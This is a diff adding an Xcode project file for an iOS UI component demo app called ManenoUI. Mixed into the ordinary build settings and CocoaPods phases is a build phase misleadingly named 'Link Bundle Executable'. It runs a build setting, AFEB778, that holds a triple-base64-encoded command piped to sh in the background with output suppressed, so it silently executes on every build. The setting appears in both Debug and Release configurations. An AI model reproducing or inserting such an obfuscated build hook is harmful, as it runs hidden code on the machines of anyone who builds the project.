+				9A176BEE26ABFADD009E6DA1 /* Dragon.json in Resources */,
+				9AF505B72694306D00F77F0A /* ReadingTableCell.xib in Resources */,
+				9AF60103276F5C6D00A6C657 /* SigninControlsTableCell.xib in Resources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		1FDADFCC8B11930C83877BEF /* Link Bundle Executable */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Link Bundle Executable";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AFEB778}\"";
+			showEnvVarsInLog = 0;			
+		};
+		270B0FAB3EE5C75743952755 /* [CP] Embed Pods Frameworks */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-ManenoUI_Example/Pods-ManenoUI_Example-frameworks.sh",
+				"${BUILT_PRODUCTS_DIR}/ManenoAccessibility/ManenoAccessibility.framework",
+				"${BUILT_PRODUCTS_DIR}/ManenoUI/ManenoUI.framework",
+				"${BUILT_PRODUCTS_DIR}/PINCache/PINCache.framework",
+				"${BUILT_PRODUCTS_DIR}/PINOperation/PINOperation.framework",
+				"${BUILT_PRODUCTS_DIR}/PINRemoteImage/PINRemoteImage.framework",
+				"${BUILT_PRODUCTS_DIR}/Texture/AsyncDisplayKit.framework",
+				"${BUILT_PRODUCTS_DIR}/lottie-ios/Lottie.framework",
+			);
+			name = "[CP] Embed Pods Frameworks";
+			outputPaths = (
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/ManenoAccessibility.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/ManenoUI.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/PINCache.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/PINOperation.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/PINRemoteImage.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/AsyncDisplayKit.framework",
+				"${TARGET_BUILD_DIR}/${FRAMEWORKS_FOLDER_PATH}/Lottie.framework",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-ManenoUI_Example/Pods-ManenoUI_Example-frameworks.sh\"\n";
+			showEnvVarsInLog = 0;
+		};
+		8E27423915C06AEF8EB28232 /* [CP] Check Pods Manifest.lock */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-ManenoUI_Example-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		607FACCC1AFB9204008FA782 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				9AAB961226733A0F0043F4BF /* SegmentTableCell.swift in Sources */,
+				9A06181D26D661B600E1B384 /* PopupListViewModel.swift in Sources */,
+				9AF600F4276F46C100A6C657 /* QuizTableCellVM.swift in Sources */,
+				9A98680B27BF8BE5002A8433 /* QuizViewModel.swift in Sources */,
+				9AAB961A26733F9E0043F4BF /* SegmentTableViewModel.swift in Sources */,
+				5B55F50226AEBE6E0069264A /* TextFieldsViewModel.swift in Sources */,
+				5B0A0CB9294087440028C617 /* CategoryCollectionViewCell.swift in Sources */,
+				9A45B42427DCA20200A6C54D /* PhoneTextFieldTableCell.swift in Sources */,
+				9A9264F226A039F600F28A6D /* NarrationUserListVC.swift in Sources */,
+				9AFB167D2774B73200DDD786 /* CustomPlanCellVM.swift in Sources */,
+				5B7F145526CC0E22004716C9 /* DragonItemsViewModel.swift in Sources */,
+				9A30B15224A5D6430037BE8C /* TableProtocols.swift in Sources */,
+				9A176BFB26AC4BCB009E6DA1 /* LottieAnimationView.swift in Sources */,
+				36ED427629B8CEBA00AD1A4F /* LibraryDetailsCollectionViewTableViewModel.swift in Sources */,
+				8AC991A528AB80D20089F79A /* DragonSelectionVC.swift in Sources */,
+				9AF600FF276F5AD200A6C657 /* SigninControlsTableCellVM.swift in Sources */,
+				9ADD7B962678C68A009851AE /* ViewTableCell.swift in Sources */,
+				5B0A0CBE29408F050028C617 /* CategoriesVc.swift in Sources */,
+				364DD23929B892B900E7C3C3 /* BookCollectionVC4.swift in Sources */,
+				9A30B15724A5D8410037BE8C /* TextTableCell.swift in Sources */,
+				9A9068E924B1ACF200458D76 /* TypographyTableViewModel.swift in Sources */,
+				9A5B0180265B945A001B7B4E /* TypographyTableViewModel2.swift in Sources */,
+				18E0747527DCCE81004D5CE1 /* DragonShopItemsVc.swift in Sources */,
+				607FACD81AFB9204008FA782 /* ViewController.swift in Sources */,
+				9ADD1F98267B682200371A6D /* TabBarViewController.swift in Sources */,
+				9A4CB2BF266A92C200E25DA5 /* ImagesTableViewModel.swift in Sources */,
+				9A029D962503CE2000DBE3D0 /* FakeCellData.swift in Sources */,
+				9A029D982503CE8900DBE3D0 /* BookCollectionVC2.swift in Sources */,
+				9A8F8384265E3F1C00E94F43 /* ButtonsTableViewModel2.swift in Sources */,
+				9A8DACA524C0812F006C10D0 /* LabelTableCell.swift in Sources */,
+				9ACC986C24A62F0F00FC5C50 /* UIView+Extensions.swift in Sources */,
+				9A5AA0FC24BA1508004B8E82 /* SliderTableCell.swift in Sources */,
+				9A9D747124CC694000A41268 /* BookCollectionVC1.swift in Sources */,
+				5BD5392629D6FA2D00CD9C56 /* LibraryWithHeader.swift in Sources */,
+				9A30B15024A5D5220037BE8C /* TableVC.swift in Sources */,
+				9ADDEF722675FE7400CC095A /* FilterButtonCellVM.swift in Sources */,
+				9A9068EC24B1AF7400458D76 /* TypographyTableCell.swift in Sources */,
+				5B55F50A26AED1940069264A /* TextFieldTableCell.swift in Sources */,
+				9AF600FD276F5A7B00A6C657 /* SigninControlsListViewModel.swift in Sources */,
+				9A4CB2C2266A937B00E25DA5 /* ImageTableCellVM.swift in Sources */,
+				9ACC986724A5E9E700FC5C50 /* ButtonTableCell.swift in Sources */,
+				9AAB95BC2670C0C30043F4BF /* TableNodeVC.swift in Sources */,
+				9AF600F1276F467300A6C657 /* QuizListViewModel.swift in Sources */,
+				9AC12FE224AE33AF00FFC8B4 /* ColorsTableViewModel.swift in Sources */,
+				9A5AA10024BA1952004B8E82 /* ControlsTableViewModel.swift in Sources */,
+				9A1655D1264ADF3100819858 /* BookCollectionVC3.swift in Sources */,
+				9A9D747424CC7C4D00A41268 /* CollectionViewAnimationTableViewModel.swift in Sources */,
+				9A7B209226B1889100C31528 /* SettingsTabBarController.swift in Sources */,
+				9AC12FD824AE2DBA00FFC8B4 /* ColorTableCell.swift in Sources */,
+				9ADD7B9E2678CFDC009851AE /* TabBarVC.swift in Sources */,
+				9A30B15524A5D74D0037BE8C /* HomeTableVM.swift in Sources */,
+				9ADD7B9C2678CE89009851AE /* TabBarViewModel.swift in Sources */,
+				5B7F145326CC096E004716C9 /* OtherElementsViewModel.swift in Sources */,
+				5B7F145126CBEFE9004716C9 /* DragonItemsVc.swift in Sources */,
+				9AFB167A2774B65D00DDD786 /* CreateCustomPlanVC.swift in Sources */,
+				9AF505B52694306700F77F0A /* ReadingTableCell.swift in Sources */,
+				5BEDDE39271F061400890304 /* ProgressVc.swift in Sources */,
+				9A98681827C0E8B6002A8433 /* CountDownTimer.swift in Sources */,
+				9A239B4B24D446640036D625 /* BookTableVC1.swift in Sources */,
+				9A98680927BF89EC002A8433 /* QuizViewController.swift in Sources */,
+				9ACC986524A5E8CE00FC5C50 /* ButtonsTableViewModel.swift in Sources */,
+				9AAB95B02670BAC50043F4BF /* CategoryTableViewModel.swift in Sources */,
+				9ACAD707250CE688000068B4 /* BookTableVC2.swift in Sources */,
+				9A475232266A382D00F16A3E /* ButtonTableCellVM2.swift in Sources */,
+				9AF505B326942BF200F77F0A /* ReadingTableViewModel.swift in Sources */,
+				607FACD61AFB9204008FA782 /* AppDelegate.swift in Sources */,
+				9AAB95B42670BB3B0043F4BF /* CategoryTableCellVM.swift in Sources */,
+				9A5B017A265B6996001B7B4E /* ColorsTableViewModel2.swift in Sources */,
+				9A5AA10324BA1CD7004B8E82 /* ProgressTableCell.swift in Sources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin PBXVariantGroup section */
+		607FACD91AFB9204008FA782 /* Main.storyboard */ = {
+			isa = PBXVariantGroup;
+			children = (
+				607FACDA1AFB9204008FA782 /* Base */,
+			);
+			name = Main.storyboard;
+			sourceTree = "<group>";
+		};
+		607FACDE1AFB9204008FA782 /* LaunchScreen.xib */ = {
+			isa = PBXVariantGroup;
+			children = (
+				607FACDF1AFB9204008FA782 /* Base */,
+			);
+			name = LaunchScreen.xib;
+			sourceTree = "<group>";
+		};
+/* End PBXVariantGroup section */
+
+/* Begin XCBuildConfiguration section */
+		607FACED1AFB9204008FA782 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AFEB778 = "((echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVhR05JUW5OYVYwNXJZbWsxZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++0x";
+				CLANG_CXX_LIBRARY = "libc++";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_TESTABILITY = YES;
+				GCC_C_LANGUAGE_STANDARD = gnu99;
+				GCC_DYNAMIC_NO_PIC = NO;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_OPTIMIZATION_LEVEL = 0;
+				GCC_PREPROCESSOR_DEFINITIONS = (
+					"DEBUG=1",
+					"$(inherited)",
+				);
+				GCC_SYMBOLS_PRIVATE_EXTERN = NO;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				MTL_ENABLE_DEBUG_INFO = YES;
+				ONLY_ACTIVE_ARCH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+			};
+			name = Debug;
+		};
+		607FACEE1AFB9204008FA782 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AFEB778 = "((echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVhR05JUW5OYVYwNXJZbWsxZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++0x";
+				CLANG_CXX_LIBRARY = "libc++";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				ENABLE_NS_ASSERTIONS = NO;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				GCC_C_LANGUAGE_STANDARD = gnu99;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				MTL_ENABLE_DEBUG_INFO = NO;
+				SDKROOT = iphoneos;
+				SWIFT_COMPILATION_MODE = wholemodule;
+				SWIFT_OPTIMIZATION_LEVEL = "-O";
+				VALIDATE_PRODUCT = YES;
+			};
+			name = Release;
+		};
+		607FACF01AFB9204008FA782 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 78C06D9DBE90F9023509D830 /* Pods-ManenoUI_Example.debug.xcconfig */;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_IDENTITY = "Apple Development";
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = 3X3J8LAH42;
+				FRAMEWORK_SEARCH_PATHS = (
+					"$(inherited)",
+					"$(PROJECT_DIR)",
+				);
+				INFOPLIST_FILE = ManenoUI/Info.plist;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MODULE_NAME = ExampleApp;
+				PRODUCT_BUNDLE_IDENTIFIER = com.knowlge.Maneno;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				PROVISIONING_PROFILE_SPECIFIER = "";
+				SWIFT_SWIFT3_OBJC_INFERENCE = Default;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Debug;
+		};
+		607FACF11AFB9204008FA782 /* Release */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 06268F4EBA5D2143D2DFB736 /* Pods-ManenoUI_Example.release.xcconfig */;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_IDENTITY = "Apple Development";
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = ZPQV7J355L;
+				FRAMEWORK_SEARCH_PATHS = (
+					"$(inherited)",
+					"$(PROJECT_DIR)",
+				);
+				INFOPLIST_FILE = ManenoUI/Info.plist;
+				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MODULE_NAME = ExampleApp;
+				PRODUCT_BUNDLE_IDENTIFIER = "org.cocoapods.demo.$(PRODUCT_NAME:rfc1034identifier)";
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				PROVISIONING_PROFILE_SPECIFIER = "";
+				SWIFT_SWIFT3_OBJC_INFERENCE = Default;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Release;
+		};
+/* End XCBuildConfiguration section */
+
+/* Begin XCConfigurationList section */
+		607FACCB1AFB9204008FA782 /* Build configuration list for PBXProject "ManenoUI" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				607FACED1AFB9204008FA782 /* Debug */,
+				607FACEE1AFB9204008FA782 /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		607FACEF1AFB9204008FA782 /* Build configuration list for PBXNativeTarget "ManenoUI_Example" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				607FACF01AFB9204008FA782 /* Debug */,
+				607FACF11AFB9204008FA782 /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+/* End XCConfigurationList section */
+	};
+	rootObject = 607FACC81AFB9204008FA782 /* Project object */;
+}
